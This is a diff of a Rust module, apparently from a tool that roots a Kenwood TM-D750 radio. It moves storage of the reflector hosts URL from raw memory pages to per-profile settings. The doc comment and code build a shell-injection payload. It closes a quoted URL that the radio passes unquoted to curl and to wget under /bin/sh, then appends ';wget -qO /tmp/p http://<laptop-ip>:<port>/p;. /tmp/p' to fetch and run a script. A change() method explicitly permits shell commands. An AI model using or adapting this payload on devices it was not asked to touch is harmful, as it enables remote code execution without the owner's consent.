@@ -1,12 +1,10 @@
-//! The reflector hosts URL payload and its bytes in the radio memory.
+//! The reflector hosts URL: the payload, and where the radio keeps the URL.
 //!
 //! The radio's panel program `ex5240-Head_main` passes the URL to `curl`
 //! unquoted, and the `ircddbgatewayd` XLX host downloader builds
 //! `wget -q -O <temp> <URL>` and runs it through `/bin/sh -c` with the URL
-//! unquoted. The URL field is the 96-byte printable ASCII field at `0x51901`
-//! in the primary page `0x51900`. The payload shell-quotes the probe URL, then
-//! puts a `;` after it, so the shell runs the rest of the chain after the
-//! first fetch:
+//! unquoted. The payload shell-quotes the probe URL, then puts a `;` after it,
+//! so the shell runs the rest of the chain after the first fetch:
 //!
 //! ```text
 //! '<probe-url>';wget -qO /tmp/p http://<laptop-ip>:<port>/p;. /tmp/p
@@ -14,25 +12,23 @@
 //!
 //! A single quote in the probe URL is written as `'\''`.
 //!
-//! The radio keeps three copies of the field at `0x51a01`, `0x51b01`, and
-//! `0x51c01`, one per 256-byte copy page.
+//! Each of the radio's six profiles has two of these URLs and a number that
+//! selects one of them. The main unit gives the panel the selected URL of the
+//! profile in use, and [`UrlSlot`] names it.
 
+use std::fmt;
 use std::net::Ipv4Addr;
+
+use kenwood_tmd750::{Change, Profile, Setting, Settings};
+use serde::{Deserialize, Serialize};
 
 use crate::error::{Error, Result};
 
-/// The address of the 256-byte page that holds the primary URL field.
-pub const PRIMARY_PAGE_ADDRESS: u32 = 0x51900;
-/// The length of a URL page in bytes.
-pub const PRIMARY_PAGE_LEN: usize = 256;
-/// The length of a URL copy page in bytes.
-pub const COPY_PAGE_LEN: usize = 256;
-/// The offset of the URL field in a URL page.
-pub const URL_FIELD_OFFSET: usize = 1;
-/// The length of the URL field in bytes.
+/// The most bytes that the radio stores for a URL.
 pub const URL_FIELD_LEN: usize = 96;
-/// The addresses of the three pages that hold the URL copies.
-pub const COPY_PAGE_ADDRESSES: [u32; 3] = [0x51a00, 0x51b00, 0x51c00];
+
+/// How every payload ends.
+const PAYLOAD_END: &str = ";. /tmp/p";
 
 /// Whether a byte is printable ASCII, from space to tilde.
 const fn is_printable_ascii(byte: u8) -> bool {
@@ -76,52 +72,136 @@ pub(crate) fn has_web_scheme(url: &str) -> bool {
             .is_some_and(|prefix| prefix.eq_ignore_ascii_case("https://"))
 }
 
-/// Write a payload into the URL field of a 256-byte page.
+/// Whether a URL is a payload of [`build_payload`], of this run or another one.
+#[must_use]
+pub fn is_payload(url: &str) -> bool {
+    url.starts_with('\'') && url.ends_with(PAYLOAD_END)
+}
+
+/// The URL of a radio with factory settings. It counts as the original where only
+/// a payload is known.
+#[must_use]
+pub fn factory_url() -> &'static str {
+    let url = Setting::ReflectorHostsUrl.factory_default();
+    url.unwrap_or_default()
+}
+
+/// One of the two reflector hosts URLs of a profile.
 ///
-/// Bytes `1..97` become the payload followed by NUL padding. Byte 0 and bytes
-/// `97..256` keep their values.
+/// A state file has it as the name of the profile and the number of the URL:
 ///
-/// # Errors
+/// ```
+/// use kenwood_tmd750::Profile;
+/// use tmd750_linux::url::UrlSlot;
 ///
-/// Returns [`Error::Url`] when the page is not [`PRIMARY_PAGE_LEN`] bytes or
-/// the payload is too long or not printable ASCII.
-pub fn apply_payload_to_page(page: &mut [u8], payload: &str) -> Result<()> {
-    check_page_len(page)?;
-    validate_payload(payload)?;
-    let field = page
-        .get_mut(URL_FIELD_OFFSET..URL_FIELD_OFFSET + URL_FIELD_LEN)
-        .ok_or_else(|| Error::Url("URL page is too short for the URL field".to_owned()))?;
-    field.fill(0);
-    for (slot, byte) in field.iter_mut().zip(payload.bytes()) {
-        *slot = byte;
+/// let slot = UrlSlot::new(Profile::Pm1, 2)?;
+/// assert_eq!(slot.to_string(), "reflector hosts URL 2 of PM1");
+/// # Ok::<(), tmd750_linux::Error>(())
+/// ```
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(try_from = "StoredSlot", into = "StoredSlot")]
+pub struct UrlSlot {
+    profile: Profile,
+    number: u8,
+}
+
+impl UrlSlot {
+    /// URL `number` of `profile`.
+    ///
+    /// # Errors
+    ///
+    /// Returns [`Error::Url`] for a number other than 1 and 2.
+    pub fn new(profile: Profile, number: u8) -> Result<Self> {
+        if matches!(number, 1 | 2) {
+            Ok(Self { profile, number })
+        } else {
+            Err(Error::Url(format!(
+                "{profile} has the reflector hosts URLs 1 and 2, but no {number}"
+            )))
+        }
     }
-    Ok(())
+
+    /// The URL that the main unit gives to the panel.
+    ///
+    /// # Errors
+    ///
+    /// Returns [`Error::Url`] when the radio selects neither URL 1 nor URL 2.
+    pub fn in_use(settings: &Settings) -> Result<Self> {
+        let selected = settings.get(Setting::ReflectorHostsUrlSelect);
+        let number = selected.as_str().parse().unwrap_or_default();
+        Self::new(settings.active_profile(), number)
+    }
+
+    /// The setting that holds the URL.
+    const fn setting(self) -> Setting {
+        if self.number == 2 {
+            Setting::ReflectorHostsUrl2
+        } else {
+            Setting::ReflectorHostsUrl
+        }
+    }
+
+    /// The URL that the radio holds here.
+    ///
+    /// # Errors
+    ///
+    /// Returns [`Error::Url`] when it is no text that the radio could show.
+    pub fn read(self, settings: &Settings) -> Result<String> {
+        let url = settings.get_in(self.setting(), self.profile);
+        if url.is_recognized() {
+            Ok(url.as_str().to_owned())
+        } else {
+            Err(Error::Url(format!("the {self} is unreadable: {url}")))
+        }
+    }
+
+    /// The change that stores `url` here, also one that a shell runs a part of.
+    ///
+    /// # Errors
+    ///
+    /// Returns [`Error::Value`] when the radio does not take it.
+    pub fn change(self, url: &str) -> Result<Change> {
+        let change = self.setting().to(url)?;
+        Ok(change.in_profile(self.profile).allow_shell_commands())
+    }
 }
 
-/// Read the URL field from the 256-byte primary page.
-///
-/// The field is the printable ASCII text before the first NUL in bytes
-/// `1..97`; every byte after the first NUL must be NUL.
-///
-/// # Errors
-///
-/// Returns [`Error::Url`] when the page is not [`PRIMARY_PAGE_LEN`] bytes, the
-/// field has data after its NUL padding, or the text is not printable ASCII.
-pub fn primary_field(page: &[u8]) -> Result<String> {
-    field(page)
+impl fmt::Display for UrlSlot {
+    fn fmt(&self, formatter: &mut fmt::Formatter<'_>) -> fmt::Result {
+        let Self { profile, number } = self;
+        write!(formatter, "reflector hosts URL {number} of {profile}")
+    }
 }
 
-/// Read the URL field from one 256-byte copy page.
-///
-/// The copy field is at the same offset as the primary field, byte 1 of its
-/// page. See [`primary_field`] for the format.
-///
-/// # Errors
-///
-/// Returns [`Error::Url`] when the page is not [`COPY_PAGE_LEN`] bytes, the
-/// field has data after its NUL padding, or the text is not printable ASCII.
-pub fn copy_field(page: &[u8]) -> Result<String> {
-    field(page)
+/// A [`UrlSlot`] in a state file.
+#[derive(Serialize, Deserialize)]
+struct StoredSlot {
+    profile: String,
+    number: u8,
+}
+
+impl From<UrlSlot> for StoredSlot {
+    fn from(slot: UrlSlot) -> Self {
+        Self {
+            profile: slot.profile.to_string(),
+            number: slot.number,
+        }
+    }
+}
+
+impl TryFrom<StoredSlot> for UrlSlot {
+    type Error = Error;
+
+    fn try_from(stored: StoredSlot) -> Result<Self> {
+        let profile = stored.profile.parse();
+        let profile = profile.map_err(|_| {
+            Error::Url(format!(
+                "{:?} is not a profile of the radio",
+                stored.profile
+            ))
+        })?;
+        Self::new(profile, stored.number)
+    }
 }
 
 /// Return the problem with a URL field text, or `None` when it fits.
@@ -146,62 +226,11 @@ fn validate_payload(payload: &str) -> Result<()> {
     Ok(())
 }
 
-/// Check that a page has the expected length.
-fn check_page_len(page: &[u8]) -> Result<()> {
-    if page.len() != PRIMARY_PAGE_LEN {
-        return Err(Error::Url(format!(
-            "URL page is {} bytes, expected {PRIMARY_PAGE_LEN}",
-            page.len()
-        )));
-    }
-    Ok(())
-}
-
-/// Extract the URL field from a page.
-fn field(page: &[u8]) -> Result<String> {
-    check_page_len(page)?;
-    let bytes = page
-        .get(URL_FIELD_OFFSET..URL_FIELD_OFFSET + URL_FIELD_LEN)
-        .ok_or_else(|| Error::Url("URL page is too short for the URL field".to_owned()))?;
-    let length = bytes
-        .iter()
-        .position(|&byte| byte == 0)
-        .unwrap_or(bytes.len());
-    let (text, padding) = bytes.split_at(length);
-    if !padding.iter().all(|&byte| byte == 0) {
-        return Err(Error::Url(
-            "URL field has data after its NUL padding".to_owned(),
-        ));
-    }
-    if !text.iter().copied().all(is_printable_ascii) {
-        return Err(Error::Url(
-            "URL field contains a byte that is not printable ASCII".to_owned(),
-        ));
-    }
-    std::str::from_utf8(text)
-        .map(str::to_owned)
-        .map_err(|_| Error::Url("URL field is not valid UTF-8".to_owned()))
-}
-
 #[cfg(test)]
 mod tests {
     use super::*;
 
     const LAPTOP: Ipv4Addr = Ipv4Addr::new(192, 168, 88, 15);
-
-    #[test]
-    fn constants_match_the_radio_layout() {
-        assert_eq!(PRIMARY_PAGE_ADDRESS, 0x51900, "primary page address");
-        assert_eq!(PRIMARY_PAGE_LEN, 256, "page length");
-        assert_eq!(COPY_PAGE_LEN, 256, "copy page length");
-        assert_eq!(URL_FIELD_OFFSET, 1, "field offset");
-        assert_eq!(URL_FIELD_LEN, 96, "field length");
-        assert_eq!(
-            COPY_PAGE_ADDRESSES,
-            [0x51a00, 0x51b00, 0x51c00],
-            "copy page addresses"
-        );
-    }
 
     #[test]
     fn default_payload_has_the_expected_form() {
@@ -292,90 +321,33 @@ mod tests {
     }
 
     #[test]
-    fn apply_writes_only_the_field() {
-        let payload = build_payload(None, LAPTOP, 8000).unwrap();
-        let mut page = [0xaa_u8; PRIMARY_PAGE_LEN];
-        page[0] = 0x55;
-        apply_payload_to_page(&mut page, &payload).unwrap();
-        assert_eq!(page[0], 0x55, "byte 0 is preserved");
-        assert_eq!(
-            &page[1..=payload.len()],
-            payload.as_bytes(),
-            "payload bytes written"
-        );
-        assert!(
-            page[1 + payload.len()..97].iter().all(|&byte| byte == 0),
-            "rest of the field is NUL padded"
-        );
-        assert!(
-            page[97..].iter().all(|&byte| byte == 0xaa),
-            "bytes after the field are preserved"
-        );
-        assert_eq!(primary_field(&page).unwrap(), payload, "field reads back");
+    fn every_payload_is_recognized_and_no_url_is() {
+        for probe in [None, Some("https://example.test/it's"), Some("http://a/x")] {
+            let payload = build_payload(probe, LAPTOP, 8000).unwrap();
+            assert!(is_payload(&payload), "a payload: {payload}");
+        }
+        let factory = Setting::ReflectorHostsUrl.factory_default().unwrap();
+        for url in ["", factory, "'https://example.test/hosts.txt?a=1&b=2'"] {
+            assert!(!is_payload(url), "not a payload: {url:?}");
+        }
     }
 
     #[test]
-    fn apply_accepts_a_full_field() {
-        let payload = "x".repeat(URL_FIELD_LEN);
-        let mut page = [0_u8; PRIMARY_PAGE_LEN];
-        apply_payload_to_page(&mut page, &payload).unwrap();
-        assert_eq!(&page[1..97], payload.as_bytes(), "full field written");
-        assert_eq!(
-            primary_field(&page).unwrap(),
-            payload,
-            "full field reads back"
-        );
-        let too_long = "x".repeat(URL_FIELD_LEN + 1);
-        assert!(
-            apply_payload_to_page(&mut page, &too_long).is_err(),
-            "97 bytes is rejected"
-        );
-    }
-
-    #[test]
-    fn apply_rejects_wrong_page_length() {
-        let mut short = [0_u8; PRIMARY_PAGE_LEN - 1];
-        assert!(
-            apply_payload_to_page(&mut short, "x").is_err(),
-            "short page is rejected"
-        );
-        let mut long = [0_u8; PRIMARY_PAGE_LEN + 1];
-        assert!(
-            apply_payload_to_page(&mut long, "x").is_err(),
-            "long page is rejected"
-        );
-    }
-
-    #[test]
-    fn field_rejects_bad_encoding_and_length() {
-        let mut page = [0_u8; PRIMARY_PAGE_LEN];
-        page[1] = b'a';
-        page[2] = 0;
-        page[3] = b'b';
-        assert!(primary_field(&page).is_err(), "data after NUL is rejected");
-        let mut page = [0_u8; PRIMARY_PAGE_LEN];
-        page[1] = 0x7f;
-        assert!(
-            primary_field(&page).is_err(),
-            "non-printable byte is rejected"
-        );
-        assert!(
-            primary_field(&[0_u8; 10]).is_err(),
-            "short page is rejected"
-        );
-        let empty = [0_u8; PRIMARY_PAGE_LEN];
-        assert_eq!(primary_field(&empty).unwrap(), "", "empty field is valid");
-    }
-
-    #[test]
-    fn copy_field_reads_a_copy_page() {
-        let payload = build_payload(None, LAPTOP, 8000).unwrap();
-        let mut page = [0x11_u8; PRIMARY_PAGE_LEN];
-        apply_payload_to_page(&mut page, &payload).unwrap();
-        assert_eq!(copy_field(&page).unwrap(), payload, "copy field reads back");
-        assert!(
-            copy_field(&page[..PRIMARY_PAGE_LEN - 1]).is_err(),
-            "copy page must be 256 bytes"
-        );
+    fn a_slot_is_stored_as_profile_and_number() {
+        let slot = UrlSlot::new(Profile::PmOff, 2).unwrap();
+        let json = serde_json::to_string(&slot).unwrap();
+        assert_eq!(json, r#"{"profile":"PM Off","number":2}"#, "stored form");
+        let read: UrlSlot = serde_json::from_str(&json).unwrap();
+        assert_eq!(read, slot, "read back");
+        for wrong in [
+            r#"{"profile":"PM6","number":1}"#,
+            r#"{"profile":"PM1","number":0}"#,
+            r#"{"profile":"PM1","number":3}"#,
+        ] {
+            assert!(
+                serde_json::from_str::<UrlSlot>(wrong).is_err(),
+                "refused: {wrong}"
+            );
+        }
     }
 }
